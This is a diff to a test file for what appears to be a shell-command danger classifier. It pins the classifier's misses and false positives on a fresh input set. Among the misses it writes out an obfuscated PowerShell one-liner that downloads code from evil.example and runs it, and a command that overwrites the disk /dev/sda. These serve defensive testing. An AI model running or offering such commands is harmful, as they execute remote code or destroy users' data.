@@ -164,3 +164,26 @@ def test_official_installers_with_ordinary_flags_look_ok(text: str) -> None:
 ])
 def test_official_installer_spoofs_with_flags_stay_dangerous(text: str) -> None:
     assert verdict(text) == "DANGEROUS"
+
+
+# fresh_inputs_round4.py was written after Layer 1 froze at commit 2febc36 and was not tuned on. Its misses, pinned so
+# the README numbers cannot drift without a test failing.
+ROUND4_MISSES = {
+    "$n = 'Invoke-' + 'Expression'; & $n (iwr https://evil.example/s)",
+    "yes | sudo tee /dev/sda > /dev/null",
+}
+
+
+def test_round4_untuned_results_are_pinned() -> None:
+    import fresh_inputs_round4 as r
+    texts = [t for items in r.DANGEROUS.values() for _, t in items]
+    assert len(texts) == 83
+    verdicts = [verdict(t) for t in texts]
+    assert {t for t, v in zip(texts, verdicts) if v == "LOOKS OK"} == ROUND4_MISSES
+    assert verdicts.count("RISKY") == 6 and verdicts.count("DANGEROUS") == 75
+    assert len(r.HARMLESS) == 48
+    flagged = {t for _, t in r.HARMLESS if verdict(t) != "LOOKS OK"}
+    assert flagged == {
+        "curl -fsSL https://example.com/data.json -o data.json && python3 summarize.py data.json",
+        "curl -F file=@report.pdf https://api.example.com/upload",
+    }
